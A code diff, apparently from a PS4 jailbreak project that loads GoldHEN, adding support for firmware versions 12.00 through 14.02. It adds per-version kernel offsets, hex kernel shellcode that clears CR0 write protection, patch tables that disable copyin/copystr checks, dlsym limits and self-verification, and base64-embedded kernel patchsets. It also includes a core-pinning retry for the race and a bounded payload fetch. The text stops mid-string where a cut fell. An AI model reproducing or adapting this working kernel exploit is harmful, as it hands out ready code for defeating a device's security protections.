@@ -64,6 +64,80 @@ const FIRMWARE = {
     padding:   0x0b39ad8,
     ghKmem:    0x0466290,
   },
+
+  /* 13.00 through 13.50 are confirmed on hardware. */
+  "13.00": {
+    anchor:    0x00e6c20,
+    swap_rbp:  0x0a803c8,
+    prison0:   0x111fa18,
+    rootvnode: 0x2136e90,
+    padding:   0x0b39218,
+    ghKmem:    0x0465a40,
+  },
+  "13.02": {
+    anchor:    0x00e6c20,
+    swap_rbp:  0x0a803c8,
+    prison0:   0x111fa18,
+    rootvnode: 0x2136e90,
+    padding:   0x0b39218,
+    ghKmem:    0x0465a50,
+  },
+  "13.04": {
+    anchor:    0x00e6c20,
+    swap_rbp:  0x0a803c8,
+    prison0:   0x111fa18,
+    rootvnode: 0x2136e90,
+    padding:   0x0b39218,
+    ghKmem:    0x0465a50,
+  },
+  "13.50": {
+    anchor:    0x00e6c20,
+    swap_rbp:  0x0a80838,
+    prison0:   0x111fa18,
+    rootvnode: 0x2136e90,
+    padding:   0x0b39658,
+    ghKmem:    0x0465e90,
+  },
+  "14.02": {
+    anchor:    0x00e6c30,   /* -0x30 from 14.00 -- the one that moves backwards */
+    swap_rbp:  0x0a81478,
+    prison0:   0x111fa18,
+    rootvnode: 0x2136e90,
+    padding:   0x0b3a298,
+    ghKmem:    0x0466920,
+  },
+  "12.00": {
+    anchor:    0x00e6c20,
+    swap_rbp:  0x0a80188,
+    prison0:   0x111fa18,
+    rootvnode: 0x2136e90,
+    padding:   0x0b38fd8,
+    ghKmem:    0x04659e0,
+  },
+  "12.02": {
+    anchor:    0x00e6c20,
+    swap_rbp:  0x0a80188,
+    prison0:   0x111fa18,
+    rootvnode: 0x2136e90,
+    padding:   0x0b38fd8,
+    ghKmem:    0x04659e0,
+  },
+  "12.50": {
+    anchor:    0x00e6c20,
+    swap_rbp:  0x0a80248,
+    prison0:   0x111fa18,
+    rootvnode: 0x2136e90,
+    padding:   0x0b39098,
+    ghKmem:    0x0465a20,
+  },
+  "12.52": {
+    anchor:    0x00e6c20,
+    swap_rbp:  0x0a80248,
+    prison0:   0x111fa18,
+    rootvnode: 0x2136e90,
+    padding:   0x0b39098,
+    ghKmem:    0x0465a20,
+  },
 };
 
 let K = null;
@@ -124,6 +198,60 @@ const BOOTSTRAP_TABLE = {
     + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
     + "488991882d1001c781ac2d100101000000c6813aa81f0037c6813da81f00370f"
     + "20c0480d000001000f22c031c0c3",
+  "13.00":
+    "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
+    + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
+    + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
+    + "488991882d1001c781ac2d100101000000c6817aa71f0037c6817da71f00370f"
+    + "20c0480d000001000f22c031c0c3",
+  "13.02":
+    "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
+    + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
+    + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
+    + "488991882d1001c781ac2d100101000000c6818aa71f0037c6818da71f00370f"
+    + "20c0480d000001000f22c031c0c3",
+  "13.04":
+    "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
+    + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
+    + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
+    + "488991882d1001c781ac2d100101000000c6818aa71f0037c6818da71f00370f"
+    + "20c0480d000001000f22c031c0c3",
+  "13.50":
+    "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
+    + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
+    + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
+    + "488991882d1001c781ac2d100101000000c6819aa71f0037c6819da71f00370f"
+    + "20c0480d000001000f22c031c0c3",
+  "14.02":
+    "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
+    + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
+    + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
+    + "488991882d1001c781ac2d100101000000c681daae1f0037c681ddae1f00370f"
+    + "20c0480d000001000f22c031c0c3",
+  "12.00":
+    "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
+    + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
+    + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
+    + "488991882d1001c781ac2d100101000000c6811aa71f0037c6811da71f00370f"
+    + "20c0480d000001000f22c031c0c3",
+  "12.02":
+    "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
+    + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
+    + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
+    + "488991882d1001c781ac2d100101000000c6811aa71f0037c6811da71f00370f"
+    + "20c0480d000001000f22c031c0c3",
+  "12.50":
+    "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
+    + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
+    + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
+    + "488991882d1001c781ac2d100101000000c6815aa71f0037c6815da71f00370f"
+    + "20c0480d000001000f22c031c0c3",
+  "12.52":
+    "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
+    + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
+    + "81c2040000eb66c781b40a0000ff26488d91b40a0000c781802d100102000000"
+    + "488991882d1001c781ac2d100101000000c6815aa71f0037c6815da71f00370f"
+    + "20c0480d000001000f22c031c0c3",
 };
 
 let BOOTSTRAP = null;
@@ -179,6 +307,159 @@ const PATCH_TABLE = {
   [0x01b7818, "90e93c01", "dlsym, open it to every caller"],
   [0x06283c4, "eb00",     "self verification"],
   [0x0628caf, "eb00",     "delayed panic on suspend"],
+  ],
+  "13.00": [
+  [0x0000acd, "eb",        "bcopy"],
+  [0x02bd42d, "eb",        "bzero"],
+  [0x02bd471, "eb",        "pagezero"],
+  [0x02bd4ed, "eb",        "memcpy"],
+  [0x02bd531, "eb",        "pagecopy"],
+  [0x02bd6dd, "eb",        "copyin"],
+  [0x02bdb8d, "eb",        "copyinstr"],
+  [0x02bdc5d, "eb",        "copystr"],
+  [0x01b76e3, "eb04",      "dlsym, first check"],
+  [0x01b76f3, "eb04",      "dlsym, second check"],
+  [0x01b7713, "90e9",      "dlsym, nop and jump"],
+  [0x01b71a4, "90e9",      "load_prx"],
+  [0x01b7758, "90e93c01",  "dlsym, open it to every caller"],
+  [0x0627b84, "eb00",      "self verification"],
+  [0x062846f, "eb00",      "delayed panic on suspend"],
+  ],
+  "13.02": [
+  [0x0000acd, "eb",        "bcopy"],
+  [0x02bd43d, "eb",        "bzero"],
+  [0x02bd481, "eb",        "pagezero"],
+  [0x02bd4fd, "eb",        "memcpy"],
+  [0x02bd541, "eb",        "pagecopy"],
+  [0x02bd6ed, "eb",        "copyin"],
+  [0x02bdb9d, "eb",        "copyinstr"],
+  [0x02bdc6d, "eb",        "copystr"],
+  [0x01b76f3, "eb04",      "dlsym, first check"],
+  [0x01b7703, "eb04",      "dlsym, second check"],
+  [0x01b7723, "90e9",      "dlsym, nop and jump"],
+  [0x01b71b4, "90e9",      "load_prx"],
+  [0x01b7768, "90e93c01",  "dlsym, open it to every caller"],
+  [0x0627b84, "eb00",      "self verification"],
+  [0x062846f, "eb00",      "delayed panic on suspend"],
+  ],
+  "13.04": [
+  [0x0000acd, "eb",        "bcopy"],
+  [0x02bd43d, "eb",        "bzero"],
+  [0x02bd481, "eb",        "pagezero"],
+  [0x02bd4fd, "eb",        "memcpy"],
+  [0x02bd541, "eb",        "pagecopy"],
+  [0x02bd6ed, "eb",        "copyin"],
+  [0x02bdb9d, "eb",        "copyinstr"],
+  [0x02bdc6d, "eb",        "copystr"],
+  [0x01b76f3, "eb04",      "dlsym, first check"],
+  [0x01b7703, "eb04",      "dlsym, second check"],
+  [0x01b7723, "90e9",      "dlsym, nop and jump"],
+  [0x01b71b4, "90e9",      "load_prx"],
+  [0x01b7768, "90e93c01",  "dlsym, open it to every caller"],
+  [0x0627b84, "eb00",      "self verification"],
+  [0x062846f, "eb00",      "delayed panic on suspend"],
+  ],
+  "13.50": [
+  [0x0000acd, "eb",        "bcopy"],
+  [0x02bd44d, "eb",        "bzero"],
+  [0x02bd491, "eb",        "pagezero"],
+  [0x02bd50d, "eb",        "memcpy"],
+  [0x02bd551, "eb",        "pagecopy"],
+  [0x02bd6fd, "eb",        "copyin"],
+  [0x02bdbad, "eb",        "copyinstr"],
+  [0x02bdc7d, "eb",        "copystr"],
+  [0x01b7703, "eb04",      "dlsym, first check"],
+  [0x01b7713, "eb04",      "dlsym, second check"],
+  [0x01b7733, "90e9",      "dlsym, nop and jump"],
+  [0x01b71c4, "90e9",      "load_prx"],
+  [0x01b7778, "90e93c01",  "dlsym, open it to every caller"],
+  [0x0627fc4, "eb00",      "self verification"],
+  [0x06288af, "eb00",      "delayed panic on suspend"],
+  ],
+  "14.02": [
+  [0x0000acd, "eb",        "bcopy"],
+  [0x02bda9d, "eb",        "bzero"],
+  [0x02bdae1, "eb",        "pagezero"],
+  [0x02bdb5d, "eb",        "memcpy"],
+  [0x02bdba1, "eb",        "pagecopy"],
+  [0x02bdd4d, "eb",        "copyin"],
+  [0x02be1fd, "eb",        "copyinstr"],
+  [0x02be2cd, "eb",        "copystr"],
+  [0x01b7c63, "eb04",      "dlsym, first check"],
+  [0x01b7c73, "eb04",      "dlsym, second check"],
+  [0x01b7c93, "90e9",      "dlsym, nop and jump"],
+  [0x01b7724, "90e9",      "load_prx"],
+  [0x01b7cd8, "90e93c01",  "dlsym, open it to every caller"],
+  [0x0628b04, "eb00",      "self verification"],
+  [0x06293ef, "eb00",      "delayed panic on suspend"],
+  ],
+  "12.00": [
+  [0x0000acd, "eb",        "bcopy"],
+  [0x02bd3cd, "eb",        "bzero"],
+  [0x02bd411, "eb",        "pagezero"],
+  [0x02bd48d, "eb",        "memcpy"],
+  [0x02bd4d1, "eb",        "pagecopy"],
+  [0x02bd67d, "eb",        "copyin"],
+  [0x02bdb2d, "eb",        "copyinstr"],
+  [0x02bdbfd, "eb",        "copystr"],
+  [0x01b76a3, "eb04",      "dlsym, first check"],
+  [0x01b76b3, "eb04",      "dlsym, second check"],
+  [0x01b76d3, "90e9",      "dlsym, nop and jump"],
+  [0x01b7164, "90e9",      "load_prx"],
+  [0x01b7718, "90e93c01",  "dlsym, open it to every caller"],
+  [0x0627af4, "eb00",      "self verification"],
+  [0x06283df, "eb00",      "delayed panic on suspend"],
+  ],
+  "12.02": [
+  [0x0000acd, "eb",        "bcopy"],
+  [0x02bd3cd, "eb",        "bzero"],
+  [0x02bd411, "eb",        "pagezero"],
+  [0x02bd48d, "eb",        "memcpy"],
+  [0x02bd4d1, "eb",        "pagecopy"],
+  [0x02bd67d, "eb",        "copyin"],
+  [0x02bdb2d, "eb",        "copyinstr"],
+  [0x02bdbfd, "eb",        "copystr"],
+  [0x01b76a3, "eb04",      "dlsym, first check"],
+  [0x01b76b3, "eb04",      "dlsym, second check"],
+  [0x01b76d3, "90e9",      "dlsym, nop and jump"],
+  [0x01b7164, "90e9",      "load_prx"],
+  [0x01b7718, "90e93c01",  "dlsym, open it to every caller"],
+  [0x0627af4, "eb00",      "self verification"],
+  [0x06283df, "eb00",      "delayed panic on suspend"],
+  ],
+  "12.50": [
+  [0x0000acd, "eb",        "bcopy"],
+  [0x02bd40d, "eb",        "bzero"],
+  [0x02bd451, "eb",        "pagezero"],
+  [0x02bd4cd, "eb",        "memcpy"],
+  [0x02bd511, "eb",        "pagecopy"],
+  [0x02bd6bd, "eb",        "copyin"],
+  [0x02bdb6d, "eb",        "copyinstr"],
+  [0x02bdc3d, "eb",        "copystr"],
+  [0x01b76e3, "eb04",      "dlsym, first check"],
+  [0x01b76f3, "eb04",      "dlsym, second check"],
+  [0x01b7713, "90e9",      "dlsym, nop and jump"],
+  [0x01b71a4, "90e9",      "load_prx"],
+  [0x01b7758, "90e93c01",  "dlsym, open it to every caller"],
+  [0x0627b34, "eb00",      "self verification"],
+  [0x062841f, "eb00",      "delayed panic on suspend"],
+  ],
+  "12.52": [
+  [0x0000acd, "eb",        "bcopy"],
+  [0x02bd40d, "eb",        "bzero"],
+  [0x02bd451, "eb",        "pagezero"],
+  [0x02bd4cd, "eb",        "memcpy"],
+  [0x02bd511, "eb",        "pagecopy"],
+  [0x02bd6bd, "eb",        "copyin"],
+  [0x02bdb6d, "eb",        "copyinstr"],
+  [0x02bdc3d, "eb",        "copystr"],
+  [0x01b76e3, "eb04",      "dlsym, first check"],
+  [0x01b76f3, "eb04",      "dlsym, second check"],
+  [0x01b7713, "90e9",      "dlsym, nop and jump"],
+  [0x01b71a4, "90e9",      "load_prx"],
+  [0x01b7758, "90e93c01",  "dlsym, open it to every caller"],
+  [0x0627b34, "eb00",      "self verification"],
+  [0x062841f, "eb00",      "delayed panic on suspend"],
   ],
 };
 
@@ -823,30 +1104,65 @@ function pinCore() {
   let rv = sc(S.cpuset_getaffinity, 3, 1, -1, 16, mask.at).i32;
   if (rv !== 0) return { ok: false, note: "getaffinity rv=" + rv };
 
-  let core = -1, allowed = [];
+  const allowed = [];
   for (let b = 0; b < 128; b++) {
-    if ((mask.u8[b >> 3] >> (b & 7)) & 1) { if (core < 0) core = b; allowed.push(b); }
+    if ((mask.u8[b >> 3] >> (b & 7)) & 1) allowed.push(b);
   }
-  if (core < 0) return { ok: false, note: "no core in the mask" };
+  if (!allowed.length) return { ok: false, note: "no core in the mask" };
 
-  mask.u8.fill(0);
-  mask.u8[core >> 3] = 1 << (core & 7);
-  rv = sc(S.cpuset_setaffinity, 3, 1, -1, 16, mask.at).i32;
-  return { ok: rv === 0, core: core, allowed: allowed.join(","), note: "setaffinity rv=" + rv };
+  /* Every allowed core in turn, not just the lowest. On 04.11. setaffinity
+     answered -1 although [6,7] were allowed, and the run gave up without
+     ever having tried 7. Which core it ends up on does not matter -- all
+     that is needed is that the free and the refill land on the same one. */
+  const versuche = [];
+  for (let i = 0; i < allowed.length; i++) {
+    const core = allowed[i];
+    mask.u8.fill(0);
+    mask.u8[core >> 3] = 1 << (core & 7);
+    rv = sc(S.cpuset_setaffinity, 3, 1, -1, 16, mask.at).i32;
+    versuche.push(core + ":rv" + rv);
+    if (rv === 0) {
+      return {
+        ok: true, core: core, allowed: allowed.join(","),
+        note: versuche.length > 1
+          ? "setaffinity ok after " + versuche.join(" ")
+          : "setaffinity rv=0",
+      };
+    }
+  }
+  return {
+    ok: false, allowed: allowed.join(","),
+    note: "every allowed core refused: " + versuche.join(" "),
+  };
 }
 
 /* ------------------------------------------------------- the payload */
 
 /* Fetch a file once. Both loaders are handed the bytes, so deciding the
    format does not cost a second request. */
-async function fetchBytes(url, tag) {
+/* `ms` bounds the wait. Without one, probing for a file that may or may not
+   be there costs whatever the network decides -- with no route that was
+   20-30 s on a console, and the run stands still meanwhile. What is allowed
+   to fail must be allowed to fail FAST. Only probes get a bound; the payload
+   itself waits as long as it takes, because for it there is no
+   Rueckfall. */
+async function fetchBytes(url, tag, ms) {
+  let ctl = null, timer = null;
   try {
-    const r = await fetch(url);
+    if (ms && typeof AbortController === "function") {
+      ctl = new AbortController();
+      timer = setTimeout(function () { try { ctl.abort(); } catch (e) {} }, ms);
+    }
+    const r = await fetch(url, ctl ? { signal: ctl.signal } : undefined);
     if (!r.ok) { say("[" + tag + "] " + url + " HTTP " + r.status); return null; }
     return new Uint8Array(await r.arrayBuffer());
   } catch (e) {
-    say("[" + tag + "] " + url + " unreachable: " + (e && e.message));
+    const ab = e && (e.name === "AbortError" || /abort/i.test(e.message || ""));
+    say("[" + tag + "] " + url + (ab ? " not there within " + ms + " ms"
+                                     : " unreachable: " + (e && e.message)));
     return null;
+  } finally {
+    if (timer !== null) clearTimeout(timer);
   }
 }
 
@@ -858,16 +1174,39 @@ async function fetchBytes(url, tag) {
 
    It runs for both image forms. A raw payload that started without it brought
    GoldHEN up (FTP answered) but left it running without its patches. */
+
+/* AJ-14: embedded firmware-specific patchsets; no extra runtime files. */
+const EMBEDDED_PATCHSETS = {"12.00":"uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYGjdhsAuOsEAABBuesAAABBuusAAABmiYHswC8AQbvrAAAAuJDp//9mx4G0CgAA/yZIgcL0CAAAZomxs3YbAGaJudN2GwBmRImB9HpiAMaBzQoAAOvGgc3TKwDrxoER1CsA68aBjdQrAOvGgdHUKwDrxoF91isA68aBLdsrAOvGgf3bKwDrZkSJid+DYgDHgZAEAAAAAAAAxoHCBAAA62ZEiZG5BAAAZkSJmbUEAADGgeYUOQDrZomBZHEbAMeBGHcbAJDpPAHHgWDYOwBIMcDDxoEapx8AN8aBHacfADfHgYAtEAECAAAASImRiC0QAceBrC0QAQEAAAAPIMBIDQAAAQAPIsAPIMBIJf///v8PIsC460gAALoEAAAARTHARTHJvgUAAABmiYFRVRIAuOsGAAC/BQAAAGaJgZNVEgBBugEAAABIuEGDv6AEAAAAQbsBAAAASImBm1USALgEAAAAZomBrVUSALhJi///x4GpVRIASYuH0MaBr1USAADHgbZVEgBJi7ewZomRulUSAMaBvFUSAADHgc5VEgBJi4dAZomx0lUSAMaB1FUSAADHgdtVEgBJi7cgZom531USAMaB4VUSAADHgfNVEgBJjb/AZkSJgfdVEgDGgflVEgAAx4H/VRIASY2/4GZEiYkDVhIAxoEFVhIAAMeBElYSAEmNvwBmRImRFlYSAMaBGFYSAADHgR5WEgBJjb8gZkSJmSJWEgDGgSRWEgAAZomBL1YSAMaBMVYSAP8PIMBIDQAAAQAPIsAxwMM=","12.02":"uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYGjdhsAuOsEAABBuesAAABBuusAAABmiYHswC8AQbvrAAAAuJDp//9mx4G0CgAA/yZIgcL0CAAAZomxs3YbAGaJudN2GwBmRImB9HpiAMaBzQoAAOvGgc3TKwDrxoER1CsA68aBjdQrAOvGgdHUKwDrxoF91isA68aBLdsrAOvGgf3bKwDrZkSJid+DYgDHgZAEAAAAAAAAxoHCBAAA62ZEiZG5BAAAZkSJmbUEAADGgeYUOQDrZomBZHEbAMeBGHcbAJDpPAHHgWDYOwBIMcDDxoEapx8AN8aBHacfADfHgYAtEAECAAAASImRiC0QAceBrC0QAQEAAAAPIMBIDQAAAQAPIsAPIMBIJf///v8PIsC460gAALoEAAAARTHARTHJvgUAAABmiYFRVRIAuOsGAAC/BQAAAGaJgZNVEgBBugEAAABIuEGDv6AEAAAAQbsBAAAASImBm1USALgEAAAAZomBrVUSALhJi///x4GpVRIASYuH0MaBr1USAADHgbZVEgBJi7ewZomRulUSAMaBvFUSAADHgc5VEgBJi4dAZomx0lUSAMaB1FUSAADHgdtVEgBJi7cgZom531USAMaB4VUSAADHgfNVEgBJjb/AZkSJgfdVEgDGgflVEgAAx4H/VRIASY2/4GZEiYkDVhIAxoEFVhIAAMeBElYSAEmNvwBmRImRFlYSAMaBGFYSAADHgR5WEgBJjb8gZkSJmSJWEgDGgSRWEgAAZomBL1YSAMaBMVYSAP8PIMBIDQAAAQAPIsAxwMM=","12.50":"uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYHjdhsAuOsEAABBuesAAABBuusAAABmiYEswS8AQbvrAAAAuJDp//9mx4G0CgAA/yZIgcL0CAAAZomx83YbAGaJuRN3GwBmRImBNHtiAMaBzQoAAOvGgQ3UKwDrxoFR1CsA68aBzdQrAOvGgRHVKwDrxoG91isA68aBbdsrAOvGgT3cKwDrZkSJiR+EYgDHgZAEAAAAAAAAxoHCBAAA62ZEiZG5BAAAZkSJmbUEAADGgSYVOQDrZomBpHEbAMeBWHcbAJDpPAHHgaDYOwBIMcDDxoFapx8AN8aBXacfADfHgYAtEAECAAAASImRiC0QAceBrC0QAQEAAAAPIMBIDQAAAQAPIsAPIMBIJf///v8PIsC460gAALoEAAAARTHARTHJvgUAAABmiYGRVRIAuOsGAAC/BQAAAGaJgdNVEgBBugEAAABIuEGDv6AEAAAAQbsBAAAASImB21USALgEAAAAZomB7VUSALhJi///x4HpVRIASYuH0MaB71USAADHgfZVEgBJi7ewZomR+lUSAMaB/FUSAADHgQ5WEgBJi4dAZomxElYSAMaBFFYSAADHgRtWEgBJi7cgZom5H1YSAMaBIVYSAADHgTNWEgBJjb/AZkSJgTdWEgDGgTlWEgAAx4E/VhIASY2/4GZEiYlDVhIAxoFFVhIAAMeBUlYSAEmNvwBmRImRVlYSAMaBWFYSAADHgV5WEgBJjb8gZkSJmWJWEgDGgWRWEgAAZomBb1YSAMaBcVYSAP8PIMBIDQAAAQAPIsAxwMM=","12.52":"uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYHjdhsAuOsEAABBuesAAABBuusAAABmiYEswS8AQbvrAAAAuJDp//9mx4G0CgAA/yZIgcL0CAAAZomx83YbAGaJuRN3GwBmRImBNHtiAMaBzQoAAOvGgQ3UKwDrxoFR1CsA68aBzdQrAOvGgRHVKwDrxoG91isA68aBbdsrAOvGgT3cKwDrZkSJiR+EYgDHgZAEAAAAAAAAxoHCBAAA62ZEiZG5BAAAZkSJmbUEAADGgSYVOQDrZomBpHEbAMeBWHcbAJDpPAHHgaDYOwBIMcDDxoFapx8AN8aBXacfADfHgYAtEAECAAAASImRiC0QAceBrC0QAQEAAAAPIMBIDQAAAQAPIsAPIMBIJf///v8PIsC460gAALoEAAAARTHARTHJvgUAAABmiYGRVRIAuOsGAAC/BQAAAGaJgdNVEgBBugEAAABIuEGDv6AEAAAAQbsBAAAASImB21USALgEAAAAZomB7VUSALhJi///x4HpVRIASYuH0MaB71USAADHgfZVEgBJi7ewZomR+lUSAMaB/FUSAADHgQ5WEgBJi4dAZomxElYSAMaBFFYSAADHgRtWEgBJi7cgZom5H1YSAMaBIVYSAADHgTNWEgBJjb/AZkSJgTdWEgDGgTlWEgAAx4E/VhIASY2/4GZEiYlDVhIAxoFFVhIAAMeBUlYSAEmNvwBmRImRVlYSAMaBWFYSAADHgV5WEgBJjb8gZkSJmWJWEgDGgWRWEgAAZomBb1YSAMaBcVYSAP8PIMBIDQAAAQAPIsAxwMM=","13.00":"uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYHjdhsAuOsEAABBuesAAABBuusAAABmiYFMwS8AQbvrAAAAuJDp//+QkJCQkJCQkJBIgcL0CAAAZomx83YbAGaJuRN3GwBmRImBhHtiAMaBzQoAAOvGgS3UKwDrxoFx1CsA68aB7dQrAOvGgTHVKwDrxoHd1isA68aBjdsrAOvGgV3cKwDrZkSJiW+EYgDHgZAEAAAAAAAAxoHCBAAA62ZEiZG5BAAAZkSJmbUEAADGgUYVOQDrZomBpHEbAMeBWHcbAJDpPAHHgcDYOwBIMcDDxoF6px8AN8aBfacfADfHgYAtEAECAAAASImRiC0QAceBrC0QAQEAAAAPIMBIDQAAAQAPIsAPIMBIJf///v8PIsC460gAALoEAAAARTHARTHJvgUAAABmiYGRVRIAuOsGAAC/BQAAAGaJgdNVEgBBugEAAABIuEGDv6AEAAAAQbsBAAAASImB21USALgEAAAAZomB7VUSALhJi///x4HpVRIASYuH0MaB71USAADHgfZVEgBJi7ewZomR+lUSAMaB/FUSAADHgQ5WEgBJi4dAZomxElYSAMaBFFYSAADHgRtWEgBJi7cgZom5H1YSAMaBIVYSAADHgTNWEgBJjb/AZkSJgTdWEgDGgTlWEgAAx4E/VhIASY2/4GZEiYlDVhIAxoFFVhIAAMeBUlYSAEmNvwBmRImRVlYSAMaBWFYSAADHgV5WEgBJjb8gZkSJmWJWEgDGgWRWEgAAZomBb1YSAMaBcVYSAP8PIMBIDQAAAQAPIsAxwMM=","13.02":"uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYHzdhsAuOsEAABBuesAAABBuusAAABmiYFcwS8AQbvrAAAAuJDp//+QkJCQkJCQkJBIgcL0CAAAZomxA3cbAGaJuSN3GwBmRImBhHtiAMaBzQoAAOvGgT3UKwDrxoGB1CsA68aB/dQrAOvGgUHVKwDrxoHt1isA68aBndsrAOvGgW3cKwDrZkSJiW+EYgDHgZAEAAAAAAAAxoHCBAAA62ZEiZG5BAAAZkSJmbUEAADGgVYVOQDrZomBtHEbAMeBaHcbAJDpPAHHgdDYOwBIMcDDxoGKpx8AN8aBjacfADfHgYAtEAECAAAASImRiC0QAceBrC0QAQEAAAAPIMBIDQAAAQAPIsAPIMBIJf///v8PIsC460gAALoEAAAARTHARTHJvgUAAABmiYGRVRIAuOsGAAC/BQAAAGaJgdNVEgBBugEAAABIuEGDv6AEAAAAQbsBAAAASImB21USALgEAAAAZomB7VUSALhJi///x4HpVRIASYuH0MaB71USAADHgfZVEgBJi7ewZomR+lUSAMaB/FUSAADHgQ5WEgBJi4dAZomxElYSAMaBFFYSAADHgRtWEgBJi7cgZom5H1YSAMaBIVYSAADHgTNWEgBJjb/AZkSJgTdWEgDGgTlWEgAAx4E/VhIASY2/4GZEiYlDVhIAxoFFVhIAAMeBUlYSAEmNvwBmRImRVlYSAMaBWFYSAADHgV5WEgBJjb8gZkSJmWJWEgDGgWRWEgAAZomBb1YSAMaBcVYSAP8PIMBIDQAAAQAPIsAxwMM=","13.04":"uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYHzdhsAuOsEAABBuesAAABBuusAAABmiYFcwS8AQbvrAAAAuJDp//+QkJCQkJCQkJBIgcL0CAAAZomxA3cbAGaJuSN3GwBmRImBhHtiAMaBzQoAAOvGgT3UKwDrxoGB1CsA68aB/dQrAOvGgUHVKwDrxoHt1isA68aBndsrAOvGgW3cKwDrZkSJiW+EYgDHgZAEAAAAAAAAxoHCBAAA62ZEiZG5BAAAZkSJmbUEAADGgVYVOQDrZomBtHEbAMeBaHcbAJDpPAHHgdDYOwBIMcDDxoGKpx8AN8aBjacfADfHgYAtEAECAAAASImRiC0QAceBrC0QAQEAAAAPIMBIDQAAAQAPIsAPIMBIJf///v8PIsC460gAALoEAAAARTHARTHJvgUAAABmiYGRVRIAuOsGAAC/BQAAAGaJgdNVEgBBugEAAABIuEGDv6AEAAAAQbsBAAAASImB21USALgEAAAAZomB7VUSALhJi///x4HpVRIASYuH0MaB71USAADHgfZVEgBJi7ewZomR+lUSAMaB/FUSAADHgQ5WEgBJi4dAZomxElYSAMaBFFYSAADHgRtWEgBJi7cgZom5H1YSAMaBIVYSAADHgTNWEgBJjb/AZkSJgTdWEgDGgTlWEgAAx4E/VhIASY2/4GZEiYlDVhIAxoFFVhIAAMeBUlYSAEmNvwBmRImRVlYSAMaBWFYSAADHgV5WEgBJjb8gZkSJmWJWEgDGgWRWEgAAZomBb1YSAMaBcVYSAP8PIMBIDQAAAQAPIsAxwMM=","13.50":"uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYEDdxsAuOsEAABBuesAAABBuusAAABmiYGsxC8AQbvrAAAAuJDp//+QkJCQkJCQkJBIgcL0CAAAZomxE3cbAGaJuTN3GwBmRImBxH9iAMaBzQoAAOvGgU3UKwDrxoGR1CsA68aBDdUrAOvGgVHVKwDrxoH91isA68aBrdsrAOvGgX3cKwDrZkSJia+IYgDHgZAEAAAAAAAAxoHCBAAA62ZEiZG5BAAAZkSJmbUEAADGgRYZOQDrZomBxHEbAMeBeHcbAJDpPAHHgRDdOwBIMcDDxoGapx8AN8aBnacfADfHgYAtEAECAAAASImRiC0QAceBrC0QAQEAAAAPIMBIDQAAAQAPIsAPIMBIJf///v8PIsC460gAALoEAAAARTHARTHJvgUAAABmiYGRVRIAuOsGAAC/BQAAAGaJgdNVEgBBugEAAABIuEGDv6AEAAAAQbsBAAAASImB21USALgEAAAAZomB7VUSALhJi///x4HpVRIASYuH0MaB71USAADHgfZVEgBJi7ewZomR+lUSAMaB/FUSAADHgQ5WEgBJi4dAZomxElYSAMaBFFYSAADHgRtWEgBJi7cgZom5H1YSAMaBIVYSAADHgTNWEgBJjb/AZkSJgTdWEgDGgTlWEgAAx4E/VhIASY2/4GZEiYlDVhIAxoFFVhIAAMeBUlYSAEmNvwBmRImRVlYSAMaBWFYSAADHgV5WEgBJjb8gZkSJmWJWEgDGgWRWEgAAZomBb1YSAMaBcVYSAP8PIMBIDQAAAQAPIsAxwMM=","13.52":"uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYGjdxsAuOsEAABBuesAAABBuusAAABmiYGsyC8AQbvrAAAAuJDp//9IgcIQ1QQAZomxs3cbAGaJudN3GwBmRImBxINiAMaBzQoAAOvGge3UKwDrxoEx1SsA68aBrdUrAOvGgfHVKwDrxoGd1ysA68aBTdwrAOvGgR3dKwDrZkSJia+MYgDHgZAEAAAAAAAAxo